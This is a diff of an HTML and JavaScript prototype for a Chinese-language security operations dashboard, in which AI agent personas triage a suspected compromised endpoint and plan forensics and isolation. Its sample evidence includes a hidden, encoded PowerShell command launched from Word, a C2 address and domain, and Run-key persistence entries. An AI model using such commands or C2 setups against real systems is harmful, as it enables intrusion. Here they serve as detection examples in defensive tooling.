+                    <div class="step"><span class="n">2</span><span>提取三台的发起进程与父进程链 <code>tree.analyze</code></span><span class="r">3 条链</span></div>
+                    <div class="step"><span class="n">3</span><span>比对三台的 DNS 缓存与文档打开记录 <code>correlate.dns</code></span><span class="r">同域名</span></div>
+                    <div class="steps-note">离线终端（AGENT-1E77B3D2）数据截止 12-09 17:23，结论仅覆盖截止前行为。</div>
+                  </div>
+                </div>
+
+                <div class="tbl-box">
+                  <table class="tbl sm">
+                    <thead><tr><th>终端</th><th>部门</th><th>首次外联</th><th>发起进程</th><th>状态</th></tr></thead>
+                    <tbody>
+                      <tr class="hot"><td>AGENT-5D0068E6</td><td>研发一部</td><td>12-10 11:42</td><td><code>powershell.exe</code></td><td><span class="tag t-red">已判失陷</span></td></tr>
+                      <tr><td>AGENT-8A21C4F0</td><td>研发一部</td><td>12-10 09:06</td><td><code>wscript.exe</code></td><td><span class="tag t-amber">待确认</span></td></tr>
+                      <tr><td>AGENT-1E77B3D2</td><td>研发二部</td><td>12-09 17:23</td><td><code>mshta.exe</code></td><td><span class="tag t-gray">离线 3h</span></td></tr>
+                    </tbody>
+                  </table>
+                </div>
+
+                <p class="ans-p"><b>共同特征 3 条</b>：三台均访问过同一域名 <code>update-cdn[.]top</code>；均由 Office 文档或快捷方式启动脚本宿主；均未安装 EDR 类软件，仅靠探针可见。第 3 台除一次外联外无其他可疑行为，<b>建议先取证再判定，不要直接隔离</b>。</p>
+
+                <div class="ans-acts">
+                  <button class="act pri" data-act="合并">合并为一个事件</button>
+                  <button class="act" data-act="批量取证">批量取证（3 台）</button>
+                  <button class="act" data-act="查询">查该域名注册信息</button>
+                </div>
+                <div class="fb"><span>有用</span><span>不准确</span><span>转工单</span>
+                  <span class="rt">引用 3 项 · 表格数据来自资产与告警库</span></div>
+              </div>
+            </div>
+
+            <!-- 切换智能体 -->
+            <div class="switch-note">已切换智能体：应急处置专家 · 继承本会话上下文（1 台终端 + 3 台关联）</div>
+
+            <!-- 提问 3 -->
+            <div class="msg user">
+              <div class="bubble">给我隔离和取证的执行顺序，我要每一步都能回滚。</div>
+            </div>
+
+            <!-- 回答 3 -->
+            <div class="msg">
+              <div class="av-sm" style="background:#b8791a">处</div>
+              <div class="ans">
+                <div class="ans-hd">
+                  <b>应急处置专家</b>
+                  <span class="tag t-amber">先取证后隔离</span>
+                  <span class="mt">用时 1.6s · 4 步 · 2 步只读</span>
+                </div>
+
+                <div class="concl amber">
+                  <div class="t">顺序不可颠倒：先固化内存，再断网</div>
+                  <p>隔离会中断已有连接并可能触发攻击者清理现场，<b>内存中的注入代码、网络连接与解密后的载荷会一并丢失</b>。取证必须在隔离之前完成。</p>
+                </div>
+
+                <div class="sop">
+                  <div class="sop-i"><span class="s">1</span><div class="bd"><b>固化内存与进程快照</b>
+                    <em>约 90s · 业务无影响 · 只读，无需回滚</em></div></div>
+                  <div class="sop-i"><span class="s">2</span><div class="bd"><b>导出证据包并校验 SHA-256</b>
+                    <em>约 40s · 业务无影响 · 只读，写入证据库可追溯</em></div></div>
+                  <div class="sop-i"><span class="s">3</span><div class="bd"><b>网络隔离（保留管理通道）</b>
+                    <em>即时生效 · 业务中断 · 一键解除，但历史连接不会恢复</em></div></div>
+                  <div class="sop-i"><span class="s">4</span><div class="bd"><b>提交处置单并通知研发一部</b>
+                    <em>约 5min · 业务无影响 · 可撤销，会写入审计日志</em></div></div>
+                </div>
+
+                <div class="risk-note">隔离会使该终端无法访问内网 ERP 与代码仓库。建议在 12:30—13:30 窗口执行，执行前与研发一部确认；本机在岗使用人：张伟（工号 4417）。</div>
+
+                <div class="ans-acts">
+                  <button class="act pri" data-act="处置单">创建处置单</button>
+                  <button class="act" data-act="通知">通知业务方</button>
+                  <button class="act" data-act="导出">导出为 SOP 文档</button>
+                </div>
+                <div class="fb"><span>有用</span><span>不准确</span><span>转工单</span>
+                  <span class="rt">方案模板：终端失陷处置 SOP v3 · 沿用上次演练口径</span></div>
               </div>
             </div>
           </div>
-        </div>
-        <div class="msg">
-          <div class="ava user">运</div>
-          <div class="bubble">这台机器的基线偏差，和上周比是变多还是变少？</div>
-        </div>
-        <div class="msg">
-          <div class="ava ai">AI</div>
-          <div class="answer" style="flex:1">
-            <h4>偏差在 12-09 22:00 后突增，此前一周平稳</h4>
-            <p>
-              该终端近 7 天平均偏差 2.1 项，12-09 22:00 之后单次比对跳到 6 项。
-              剔除 <code>pid</code>、登录时间这类每轮必变字段后仍为 4 项，说明是真的新增，
-              不是快照噪声（比对口径已按类型过滤不稳定字段）。
-            </p>
-            <div class="evidence">
-              <span class="chip">7 天偏差曲线</span>
-              <span class="chip">逐项 Visual Diff</span>
+
+          <!-- 输入区 -->
+          <div class="composer">
+            <div class="chips" id="chipRow"></div>
+            <div class="box">
+              <textarea id="qInput" rows="1" placeholder="问点什么…例如：这台机器的外联有没有 C2 心跳特征？"></textarea>
+              <button class="send" id="sendBtn">发送</button>
             </div>
-            <div class="answer-foot">
-              <span>置信度 高 · 已排除 pid 抖动</span>
-              <div class="acts"><button class="mini">打开时间线</button></div>
-            </div>
+            <div class="c-hint">结论来自平台内数据，每条附依据与置信度；隔离、卸载、改配置等动作只出方案，需人工确认后执行。</div>
           </div>
         </div>
       </div>
-    </section>
+    </div>
+
   </main>
 
-  <!-- 右栏建议 -->
+  <!-- ==================== 右栏 ==================== -->
   <aside class="aside">
-    <div class="aside-inner">
-      <h2>今日建议</h2>
-      <div class="sub">按影响面排序 · 3 条</div>
+    <!-- 管理视图右栏 -->
+    <div id="aside-exec">
+      <div class="aside-inner">
+        <h2>向智能体提问</h2>
+        <div class="sub">面向管理与决策 · 答案附数据依据</div>
 
-      <div class="adv">
-        <div class="hd"><b>隔离疑似失陷终端</b><span class="tag t-red">P0</span></div>
-        <p>AGENT-5D0068E6…（研发一部）建议先取证再隔离，避免直接断网丢失内存证据。</p>
-        <div class="meta">
-          <span>影响 1 台</span><span>·</span>
-          <span class="conf">置信度<span class="bar"><i style="width:78%"></i></span></span>
+        <div class="q">这个月的安全投入产出如何？
+          <em>会汇总 MTTR、自动归并、人力节省与事件损失</em></div>
+        <div class="q">哪些部门需要我推动整改？
+          <em>按部门风险排名，附未达标项与责任部门</em></div>
+        <div class="q">等保测评能不能过？
+          <em>逐条比对 68 项，列出会影响结论的不达标项</em></div>
+        <div class="q">和上个月比，风险是升了还是降了？
+          <em>给出趋势判断与三条主要变化</em></div>
+
+        <div class="adv" style="border-color:#f0e0bf;background:#fffdf7">
+          <div class="hd"><b>本周一句话结论</b><span class="tag t-amber">需关注</span></div>
+          <p>风险集中在 2 个部门、1 台终端、2 条合规条款。已处置的事项都有留痕，可作为月底汇报素材。</p>
+          <div class="meta">
+            <span>依据 42 项指标</span><span>·</span>
+            <span class="conf">置信度<span class="bar"><i style="width:88%"></i></span></span>
+          </div>
+          <button class="go">生成汇报材料</button>
         </div>
-        <button class="go">生成取证 + 隔离任务</button>
+
+        <div class="stamp">
+          报告快照：2026-12-10 13:00<br>
+          本次分析调用 11 个预置查询，未调用外部模型。<br>
+          数字与明细页一致，可逐项下钻核对。
+        </div>
+      </div>
+    </div>
+
+    <!-- 运营视图右栏 -->
+    <div id="aside-ops" style="display:none">
+      <div class="aside-inner">
+        <h2>今日建议</h2>
+        <div class="sub">按影响面排序 · 3 条</div>
+
+        <div class="adv">
+          <div class="hd"><b>隔离疑似失陷终端</b><span class="tag t-red">P0</span></div>
+          <p>AGENT-5D0068E6（研发一部）建议先取证再隔离，避免直接断网丢失内存证据。</p>
+          <div class="meta">
+            <span>影响 1 台</span><span>·</span>
+            <span class="conf">置信度<span class="bar"><i style="width:86%"></i></span></span>
+          </div>
+          <button class="go">生成取证 + 隔离任务</button>
+        </div>
+
+        <div class="adv">
+          <div class="hd"><b>排查同 IP 外联的另外 2 台</b><span class="tag t-red">P0</span></div>
+          <p>45.32.11.9 在 3 台终端出现，除已定位的 1 台外，另 2 台尚未确认是否为误报。</p>
+          <div class="meta">
+            <span>影响 2 台</span><span>·</span>
+            <span class="conf">置信度<span class="bar"><i style="width:72%"></i></span></span>
+          </div>
+          <button class="go">批量取证</button>
+        </div>
+
+        <div class="adv">
+          <div class="hd"><b>抑制 3 条高噪声规则</b><span class="tag t-amber">P1</span></div>
+          <p>本周 89 条告警来自这 3 条规则且已确认误报，抑制后可减少约 40% 噪声。</p>
+          <div class="meta">
+            <span>影响 89 条告警</span><span>·</span>
+            <span class="conf">置信度<span class="bar"><i style="width:91%"></i></span></span>
+          </div>
+          <button class="go ghost">查看规则明细</button>
+        </div>
+
+        <div class="stamp">
+          本班次新增 40 条，已处置 23 条。<br>
+          遗留 17 条将在交接单中带因果说明。<br>
+          所有处置动作写入审计日志，可回滚。
+        </div>
+      </div>
+    </div>
+
+    <!-- 智能问答右栏 -->
+    <div id="aside-chat" style="display:none">
+      <div class="aside-inner">
+        <h2 style="display:flex;align-items:center;justify-content:space-between">智能体
+          <span class="hint" style="font-size:10.5px;color:var(--ink-3);font-weight:400">4 个角色</span></h2>
+        <div class="sub">角色决定可调用的 Skill 白名单与输出模板</div>
+
+        <div class="ag on" data-a="ta">
+          <div class="av" style="background:#d93a2b">威</div>
+          <div class="tx"><b>威胁分析专家</b><span>研判告警、还原证据链、映射 ATT&amp;CK</span></div>
+          <div class="pk"></div>
+        </div>
+        <div class="ag" data-a="ir">
+          <div class="av" style="background:#b8791a">处</div>
+          <div class="tx"><b>应急处置专家</b><span>处置顺序、影响面、回滚方案</span></div>
+          <div class="pk"></div>
+        </div>
+        <div class="ag" data-a="ov">
+          <div class="av" style="background:#2450e6">总</div>
+          <div class="tx"><b>运营总览专家</b><span>趋势、投入产出、整改归属</span></div>
+          <div class="pk"></div>
+        </div>
+        <div class="ag" data-a="bc">
+          <div class="av" style="background:#6b3fd4">基</div>
+          <div class="tx"><b>基线合规专家</b><span>偏差归因、等保条款映射</span></div>
+          <div class="pk"></div>
+        </div>
       </div>
 
-      <div class="adv">
-        <div class="hd"><b>优先处置 3 条 CRITICAL</b><span class="tag t-red">P0</span></div>
-        <p>3 条未处置 CRITICAL 全部集中在同一终端，处理这一台即可清空高危队列。</p>
-        <div class="meta">
-          <span>影响 1 台 / 3 条告警</span><span>·</span>
-          <span class="conf">置信度<span class="bar"><i style="width:84%"></i></span></span>
+      <div class="aside-inner" style="margin-top:12px">
+        <h2 style="display:flex;align-items:center;justify-content:space-between">已启用 Skill
+          <span class="hint" id="skillCnt" style="font-size:10.5px;color:var(--ink-3);font-weight:400">5 / 7</span></h2>
+        <div class="sub">可扩展 · 每个 Skill 声明用途与权限级别</div>
+
+        <div id="skillList">
+          <div class="skl"><div class="nm"><b>终端取证</b><em>内存 / 进程 / 网络快照 · 需确认</em></div>
+            <div class="sw on" data-s="forensic"><i></i></div></div>
+          <div class="skl"><div class="nm"><b>进程树解析</b><em>还原父子进程与完整命令行 · 只读</em></div>
+            <div class="sw on" data-s="tree"><i></i></div></div>
+          <div class="skl"><div class="nm"><b>全网关联</b><em>同 IP / 域名 / 文件跨终端比对 · 只读</em></div>
+            <div class="sw on" data-s="correlate"><i></i></div></div>
+          <div class="skl"><div class="nm"><b>情报查询</b><em>IP / 域名 / 样本信誉 · 需授权</em></div>
+            <div class="sw on" data-s="intel"><i></i></div></div>
+          <div class="skl"><div class="nm"><b>基线比对</b><em>ACTIVE 与全网模板逐项比对 · 只读</em></div>
+            <div class="sw on" data-s="baseline"><i></i></div></div>
+          <div class="skl"><div class="nm"><b>合规映射</b><em>等保 2.0 条款逐条对照 · 只读</em></div>
+            <div class="sw" data-s="compliance"><i></i></div></div>
+          <div class="skl"><div class="nm"><b>报告生成</b><em>日报 / 周报 / 事件报告模板 · 只读</em></div>
+            <div class="sw" data-s="report"><i></i></div></div>
         </div>
-        <button class="go">批量转工单</button>
+
+        <div class="risk-note" style="margin-top:9px">Skill 只能调用<b>预置只读查询</b>；自由 SQL、任意命令、批量处置一律禁用。每次调用写入审计日志。</div>
       </div>
 
-      <div class="adv">
-        <div class="hd"><b>补推探针升级任务</b><span class="tag t-amber">P1</span></div>
-        <p>112 台终端未执行 USB 管控策略，需升级探针到含管控的版本。</p>
-        <div class="meta">
-          <span>影响 112 台</span><span>·</span>
-          <span class="conf">置信度<span class="bar"><i style="width:66%"></i></span></span>
-        </div>
-        <button class="go ghost">先灰度 10 台</button>
-      </div>
-
-      <div class="stamp">
-        报告快照：2026-12-10 13:00<br>
-        本次分析调用 6 个预置查询，未调用外部模型。<br>
-        所有结论均可在「依据」中回溯到原始记录。
+      <div class="aside-inner" style="margin-top:12px">
+        <h2>本会话上下文</h2>
+        <div class="sub">可人工增删 · 切换智能体后继承</div>
+        <div class="kv"><div class="k">绑定终端</div><div class="v"><b>AGENT-5D0068E6</b> · 研发一部 · 张伟</div></div>
+        <div class="kv"><div class="k">关联告警</div><div class="v">4 条（2 条 P0）</div></div>
+        <div class="kv"><div class="k">关联终端</div><div class="v">3 台 · 同 C2 外联</div></div>
+        <div class="kv" style="margin-bottom:0"><div class="k">数据截止</div><div class="v">2026-12-10 13:00</div></div>
+        <div class="stamp" style="margin-top:10px;padding-top:9px">已问 3 轮 · 上下文摘要 1.2KB<br>不携带其他终端的原始日志</div>
       </div>
     </div>
   </aside>
 </div>
+
+<script>
+(function () {
+  var $ = function (id) { return document.getElementById(id); };
+
+  var AGENTS = {
+    ta: { n: '威胁分析专家', s: '威', c: '#d93a2b', d: '研判告警、还原证据链、映射 ATT&CK',
+          ph: '问点什么…例如：这台机器的外联有没有 C2 心跳特征？' },
+    ir: { n: '应急处置专家', s: '处', c: '#b8791a', d: '处置顺序、影响面、回滚方案',
+          ph: '问点什么…例如：隔离会不会影响业务，能回滚吗？' },
+    ov: { n: '运营总览专家', s: '总', c: '#2450e6', d: '趋势、投入产出、整改归属',
+          ph: '问点什么…例如：这个月安全投入产出怎么算？' },
+    bc: { n: '基线合规专家', s: '基', c: '#6b3fd4', d: '偏差归因、等保条款映射',
+          ph: '问点什么…例如：这 6 项基线偏差是正常的吗？' }
+  };
+
+  var SKILLS = [
+    { id: 'forensic',  n: '终端取证', on: true },
+    { id: 'tree',      n: '进程树解析', on: true },
+    { id: 'correlate', n: '全网关联', on: true },
+    { id: 'intel',     n: '情报查询', on: true },
+    { id: 'baseline',  n: '基线比对', on: true },
+    { id: 'compliance',n: '合规映射', on: false },
+    { id: 'report',    n: '报告生成', on: false }
+  ];
+
+  var SUGS = {
+    ta: ['外联有 C2 心跳特征吗', '另外 2 台要一起隔离吗', '这条为什么判 P0'],
+    ir: ['隔离和取证的可回滚顺序', '隔离影响哪些业务', '执行前通知谁'],
+    ov: ['本周风险升还是降', '哪些部门要推动整改', '投入产出怎么算'],
+    bc: ['等保测评能不能过', '这 6 项偏差正常吗', 'Win7 缺哪些基线项']
+  };
+
+  var TITLES = {
+    exec: ['安全运营管理视图', '近 7 天 ｜ 128 台终端 · 5 个部门 ｜ 数据源：资产 / 告警 / 基线 / 合规'],
+    ops:  ['安全运营工作台', '今日 08:00 — 20:00 ｜ 待办 17 条 · P0 2 条 ｜ 数据实时刷新（30s）'],
+    chat: ['智能问答', '3 个会话 ｜ 当前智能体：威胁分析专家 ｜ 上下文：终端 1 台 · 告警 4 条 · 关联 3 台']
+  };
+
+  var curAgent = 'ta';
+
+  /* ---------------- 视图切换 ---------------- */
+  var btns = document.querySelectorAll('.view-switch button');
+  function applyView(v) {
+    for (var j = 0; j < btns.length; j++) {
+      btns[j].classList.toggle('on', btns[j].getAttribute('data-view') === v);
+    }
+    $('view-exec').style.display   = v === 'exec' ? '' : 'none';
+    $('view-ops').style.display    = v === 'ops'  ? '' : 'none';
+    $('view-chat').style.display   = v === 'chat' ? '' : 'none';
+    $('aside-exec').style.display  = v === 'exec' ? '' : 'none';
+    $('aside-ops').style.display   = v === 'ops'  ? '' : 'none';
+    $('aside-chat').style.display  = v === 'chat' ? '' : 'none';
+
+    var isChat = v === 'chat';
+    $('dateSeg').style.display   = isChat ? 'none' : '';
+    $('btnExport').style.display = isChat ? 'none' : '';
+    $('btnReport').textContent   = isChat ? '导出会话' : '生成运营日报';
+
+    $('pageTitle').textContent = TITLES[v][0];
+    $('pageSub').textContent   = isChat && curAgent !== 'ta'
+      ? '3 个会话 ｜ 当前智能体：' + AGENTS[curAgent].n + ' ｜ 上下文：终端 1 台 · 告警 4 条 · 关联 3 台'
+      : TITLES[v][1];
+
+    var navs = document.querySelectorAll('.nav a[data-nav]');
+    for (var k = 0; k < navs.length; k++) {
+      navs[k].classList.toggle('on', navs[k].getAttribute('data-nav') === v);
+    }
+    if (history.replaceState) history.replaceState(null, '', '#' + v);
+  }
+
+  for (var i = 0; i < btns.length; i++) {
+    btns[i].addEventListener('click', function () { applyView(this.getAttribute('data-view')); });
+  }
+  var navs = document.querySelectorAll('.nav a[data-nav]');
+  for (var n = 0; n < navs.length; n++) {
+    navs[n].addEventListener('click', function (e) {
+      e.preventDefault(); applyView(this.getAttribute('data-nav'));
+    });
+  }
+
+  /* ---------------- 智能体 ---------------- */
+  function applyAgent(id) {
+    curAgent = id;
+    var a = AGENTS[id];
+    $('chatAv').style.background = a.c;
+    $('chatAv').textContent = a.s;
+    $('chatName').textContent = a.n;
+    $('chatDesc').textContent = a.d;
+    $('qInput').placeholder = a.ph;
+
+    var list = document.querySelectorAll('#aside-chat .ag');
+    for (var i = 0; i < list.length; i++) {
+      list[i].classList.toggle('on', list[i].getAttribute('data-a') === id);
+    }
+    renderSugs();
+    renderChips();
+    if ($('view-chat').style.display !== 'none') applyView('chat');
+  }
+
+  var agEls = document.querySelectorAll('#aside-chat .ag');
+  for (var i2 = 0; i2 < agEls.length; i2++) {
+    agEls[i2].addEventListener('click', function () { applyAgent(this.getAttribute('data-a')); });
+  }
+
+  /* ---------------- 快捷提问 ---------------- */
+  function renderSugs() {
+    var row = $('sugRow'), arr = SUGS[curAgent], h = '';
+    for (var i = 0; i < arr.length; i++) h += '<button class="sg">' + arr[i] + '</button>';
+    row.innerHTML = h;
+  }
+  $('sugRow').addEventListener('click', function (e) {
+    if (e.target.classList.contains('sg')) {
+      $('qInput').value = e.target.textContent;
+      $('qInput').focus();
+      autoGrow();
+    }
+  });
+
+  /* ---------------- Skill ---------------- */
+  function renderChips() {
+    var a = AGENTS[curAgent], on = [], h = '';
+    for (var i = 0; i < SKILLS.length; i++) if (SKILLS[i].on) on.push(SKILLS[i]);
+
+    h += '<span class="chip agent">' + a.s + ' ' + a.n + '</span>';
+    for (var j = 0; j < on.length && j < 4; j++) {
+      h += '<span class="chip skill" data-un="' + on[j].id + '">' + on[j].n + '<span class="x">×</span></span>';
+    }
+    if (on.length > 4) h += '<span class="chip skill" style="border-style:dashed">+' + (on.length - 4) + '</span>';
+    h += '<span class="chip add" id="chipAdd">＋ Skill</span>';
+    $('chipRow').innerHTML = h;
+
+    var enabled = on.length;
+    $('skillCnt').textContent = enabled + ' / ' + SKILLS.length;
+    var sws = document.querySelectorAll('#skillList .sw');
+    for (var k = 0; k < sws.length; k++) {
+      var sid = sws[k].getAttribute('data-s');
+      for (var m = 0; m < SKILLS.length; m++) {
+        if (SKILLS[m].id === sid) sws[k].classList.toggle('on', SKILLS[m].on);
+      }
+    }
+  }
+  function toggleSkill(id) {
+    for (var i = 0; i < SKILLS.length; i++) if (SKILLS[i].id === id) SKILLS[i].on = !SKILLS[i].on;
+    renderChips();
+  }
+  $('skillList').addEventListener('click', function (e) {
+    var sw = e.target.closest('.sw');
+    if (!sw) return;
+    var wasOn = sw.classList.contains('on');
+    toggleSkill(sw.getAttribute('data-s'));
+    toast('已' + (wasOn ? '关闭' : '启用') + ' Skill，下一次提问生效');
+  });
+  $('chipRow').addEventListener('click', function (e) {
+    if (e.target.classList.contains('x')) {
+      var chip = e.target.closest('.chip');
+      if (chip) toggleSkill(chip.getAttribute('data-un'));
+      return;
+    }
+    if (e.target.id === 'chipAdd') {
+      toast('原型演示：可上传 skill.yaml 注册，或接入远程 Skill 服务');
+    }
+  });
+
+  /* ---------------- 渲染工具 ---------------- */
+  function hdr(name, cls, tag, mt) {
+    return '<div class="ans-hd"><b>' + name + '</b><span class="tag ' + cls + '">' + tag +
+      '</span><span class="mt">' + mt + '</span></div>';
+  }
+  function stepsHTML(title, rows, open) {
+    var h = '<div class="steps' + (open ? ' open' : '') + '" data-steps><div class="steps-hd" data-toggle>' +
+      '<span class="ic">✓</span>' + title + '<span class="chev">' + (open ? '收起' : '展开') + '</span></div><div class="steps-body">';
+    for (var i = 0; i < rows.length; i++) {
+      h += '<div class="step"><span class="n">' + rows[i][0] + '</span><span>' + rows[i][1] +
+        ' <code>' + rows[i][2] + '</code></span><span class="r">' + rows[i][3] + '</span></div>';
+    }
+    return h + '<div class="steps-note">原型演示：以上为样例数据，接入 insight-service 后由真实查询结果填充。</div></div></div>';
+  }
+  function conclHTML(kind, t, p) {
+    return '<div class="concl ' + kind + '"><div class="t">' + t + '</div><p>' + p + '</p></div>';
+  }
+  function evHTML(items) {
+    var h = '<div class="ev-list">';
+    for (var i = 0; i < items.length; i++) {
+      h += '<div class="ev"><span class="no">' + (i + 1) + '</span><div class="bd"><b>' + items[i][0] + '</b>' +
+        (items[i][1] ? '<code>' + items[i][1] + '</code>' : '') +
+        '<em>来源：' + items[i][2] + '</em></div></div>';
+    }
+    return h + '</div>';
+  }
+  function sopHTML(items) {
+    var h = '<div class="sop">';
+    for (var i = 0; i < items.length; i++) {
+      h += '<div class="sop-i"><span class="s">' + (i + 1) + '</span><div class="bd"><b>' + items[i][0] +
+        '</b><em>' + items[i][1] + '</em></div></div>';
+    }
+    return h + '</div>';
+  }
+  function actsHTML(items, note) {
+    var h = '<div class="ans-acts">';
+    for (var i = 0; i < items.length; i++) h += '<button class="act ' + items[i][1] + '">' + items[i][0] + '</button>';
+    if (note) h += '<span class="cf">' + note + '</span>';
+    return h + '</div>';
+  }
+  function fbHTML(rt) {
+    return '<div class="fb"><span>有用</span><span>不准确</span><span>转工单</span><span class="rt">' + rt + '</span></div>';
+  }
+  function tblHTML(head, rows) {
+    var h = '<div class="tbl-box"><table class="tbl sm"><thead><tr>';
+    for (var i = 0; i < head.length; i++) h += '<th>' + head[i] + '</th>';
+    h += '</tr></thead><tbody>';
+    for (var r = 0; r < rows.length; r++) {
+      h += '<tr' + (rows[r].hot ? ' class="hot"' : '') + '>';
+      for (var c = 0; c < rows[r].c.length; c++) h += '<td>' + rows[r].c[c] + '</td>';
+      h += '</tr>';
+    }
+    return h + '</tbody></table></div>';
+  }
+
+  /* ---------------- 按角色的回答模板 ---------------- */
+  function taReply() {
+    return hdr('威胁分析专家', 't-red', '已研判', '置信度 84% · 引用 3 项') +
+      stepsHTML('已执行 4 步分析 · 9 个预置查询', [
+        ['1', '读取终端属性、责任人与在线状态', 'asset.get', '1 命中'],
+        ['2', '拉取近 24h 告警并归并 IOCs', 'alert.query', '4 命中'],
+        ['3', '取外联五元组与归属进程路径', 'net.conn', '3 命中'],
+        ['4', '与 ACTIVE 基线逐项比对', 'baseline.diff', '6 偏差']
+      ], false) +
+      conclHTML('', '结论：高度可疑，建议先取证再决策',
+        '已命中 2 条高危特征：<b>隐藏窗口 PowerShell</b> 与 <b>同一 C2 的持续外联</b>。当前未见横向移动，但该 IP 已在另外 2 台终端出现。') +
+      evHTML([
+        ['隐藏窗口 PowerShell 由 Office 文档拉起', 'winword.exe → powershell -nop -w hidden -enc …', '进程快照 + 4688，命令行由 PEB 补读'],
+        ['外联持续 42 分钟，进程与告警一致', '45.32.11.9:8443 · PID 6184', '网络连接表（GetExtendedTcpTable）'],
+        ['基线新增 2 项自启动', 'HKCU\\…\\Run\\Updater　HKCU\\…\\Run\\SvcHost', '基线比对，偏差 6 项']
+      ]) +
+      actsHTML([['生成取证任务', 'pri'], ['隔离终端（需审批）', 'danger']], '处置需人工确认，智能体只出方案不执行') +
+      fbHTML('引用 3 项 · 可逐项下钻核对');
+  }
+
+  function irReply() {
+    return hdr('应急处置专家', 't-amber', '先取证后隔离', '4 步 · 其中 2 步只读') +
+      conclHTML('amber', '顺序不可颠倒：先固化内存，再断网',
+        '隔离会中断已有连接并可能触发攻击者清理现场，<b>内存中的注入代码、网络连接与解密后的载荷会一并丢失</b>。取证必须在隔离之前完成。') +
+      sopHTML([
+        ['固化内存与进程快照', '约 90s · 业务无影响 · 只读，无需回滚'],
+        ['导出证据包并校验 SHA-256', '约 40s · 业务无影响 · 只读，写入证据库可追溯'],
+        ['网络隔离（保留管理通道）', '即时生效 · 业务中断 · 一键解除，但历史连接不会恢复'],
+        ['提交处置单并通知业务方', '约 5min · 业务无影响 · 可撤销，写入审计日志']
+      ]) +
+      '<div class="risk-note">隔离会使该终端无法访问内网 ERP 与代码仓库。建议在业务低峰窗口执行，执行前与使用人所在部门确认。</div>' +
+      actsHTML([['创建处置单', 'pri'], ['通知业务方', ''], ['导出为 SOP', '']], '') +
+      fbHTML('方案模板：终端失陷处置 SOP v3');
+  }
+
+  function ovReply() {
+    return hdr('运营总览专家', 't-blue', '风险持平略降', '近 7 天 · 128 台终端') +
+      stepsHTML('已执行 3 步分析 · 21 项指标', [
+        ['1', '汇总告警量、处置率与 MTTR', 'metric.ops', '42 项'],
+        ['2', '按部门聚合风险评分', 'risk.byDept', '5 部门'],
+        ['3', '比对上周基线与合规缺口', 'trend.week', '2 项']
+      ], false) +
+      conclHTML('blue', '结论：整体可控，整改集中在 2 个部门',
+        'MTTR 下降 18%，误报自动归并节省约 4.2 人时；<b>未发生数据外泄与业务中断</b>。风险集中在运维中心与研发一部，均为合规与探针覆盖问题。') +
+      tblHTML(['部门', '风险分', '主要缺口', '状态'], [
+        { c: ['运维中心', '71', '2 项等保不达标', '<span class="tag t-red">需整改</span>'] },
+        { c: ['研发一部', '58', '3 台终端未装探针', '<span class="tag t-amber">待补</span>'] },
+        { c: ['研发二部', '34', 'Win7 存量 8 台', '<span class="tag t-gray">观察</span>'] }
+      ]) +
+      actsHTML([['生成汇报材料', 'pri'], ['导出部门整改清单', '']], '') +
+      fbHTML('引用 42 项指标 · 与明细页口径一致');
+  }
+
+  function bcReply() {
+    return hdr('基线合规专家', 't-violet', '2 项影响结论', '等保 2.0 · 68 项') +
+      stepsHTML('已执行 3 步分析 · 68 项条款', [
+        ['1', '读取最新合规自评结果', 'compliance.map', '66/68'],
+        ['2', '定位不达标项对应基线偏差', 'baseline.diff', '6 偏差'],
+        ['3', '判断偏差是否为正常业务变更', 'baseline.reason', '4 正常']
+      ], false) +
+      conclHTML('violet', '结论：2 项不达标会直接影响测评结论',
+        '其余 66 项达标。两项缺口均为<b>可整改项</b>，无技术阻碍，整改后不影响复测。') +
+      tblHTML(['条款', '要求', '现状', '影响'], [
+        { c: ['8.1.4.2 身份鉴别', '登录失败处理', '未配置锁定策略', '<span class="tag t-red">直接扣分</span>'] },
+        { c: ['8.1.4.3 访问控制', '默认账户改名', 'administrator 未改名', '<span class="tag t-amber">可能追问</span>'] }
+      ]) +
+      actsHTML([['导出整改清单', 'pri'], ['生成自评报告', '']], '') +
+      fbHTML('引用 68 项条款 · 可跳到对应终端明细');
+  }
+
+  var REPLAY = { ta: taReply, ir: irReply, ov: ovReply, bc: bcReply };
+
+  /* ---------------- 消息流 ---------------- */
+  function nearBottom() {
+    var s = $('stream');
+    return s.scrollHeight - s.scrollTop - s.clientHeight < 120;
+  }
+  function scrollBottom() {
+    var s = $('stream');
+    s.scrollTop = s.scrollHeight;
+  }
+  function initSteps(root) {
+    var boxes = root.querySelectorAll('[data-steps]');
+    for (var i = 0; i < boxes.length; i++) {
+      (function (box) {
+        var hd = box.querySelector('[data-toggle]');
+        if (!hd || hd.getAttribute('data-bound')) return;
+        hd.setAttribute('data-bound', '1');
+        hd.addEventListener('click', function () {
+          box.classList.toggle('open');
+          var chev = hd.querySelector('.chev');
+          if (chev) chev.textContent = box.classList.contains('open') ? '收起' : '展开';
+        });
+      })(boxes[i]);
+    }
+  }
+
+  function addUser(text) {
+    var d = document.createElement('div');
+    d.className = 'msg user';
+    d.innerHTML = '<div class="bubble">' + text.replace(/[<>]/g, function (c) {
+      return c === '<' ? '&lt;' : '&gt;';
+    }) + '</div>';
+    $('stream').appendChild(d);
+  }
+
+  function addThinking() {
+    var a = AGENTS[curAgent];
+    var d = document.createElement('div');
+    d.className = 'msg';
+    d.innerHTML = '<div class="av-sm" style="background:' + a.c + '">' + a.s + '</div>' +
+      '<div class="ans"><div class="ans-hd"><b>' + a.n + '</b><span class="mt">正在查询平台数据</span></div>' +
+      '<div class="steps"><div class="steps-hd"><span class="ic">⋯</span>执行中 ' +
+      '<span class="dots"><i></i><i></i><i></i></span></div></div></div>';
+    $('stream').appendChild(d);
+    return d;
+  }
+
+  function send() {
+    var input = $('qInput');
+    var q = input.value.trim();
+    if (!q) return;
+
+    var stick = nearBottom();
+    input.value = '';
+    autoGrow();
+    addUser(q);
+    var holder = addThinking();
+    if (stick) scrollBottom();
+
+    setTimeout(function () {
+      var a = AGENTS[curAgent];
+      holder.innerHTML = '<div class="av-sm" style="background:' + a.c + '">' + a.s + '</div>' +
+        '<div class="ans">' + REPLAY[curAgent]() + '</div>';
+      initSteps(holder);
+      if (stick || nearBottom()) scrollBottom();
+    }, 760);
+  }
+
+  $('sendBtn').addEventListener('click', send);
+  $('qInput').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter' && !e.shiftKey) { e.preventDefault(); send(); }
+  });
+
+  function autoGrow() {
+    var t = $('qInput');
+    t.style.height = 'auto';
+    t.style.height = Math.min(t.scrollHeight, 88) + 'px';
+  }
+  $('qInput').addEventListener('input', autoGrow);
+
+  /* ---------------- 新建会话 ---------------- */
+  $('newConv').addEventListener('click', function () {
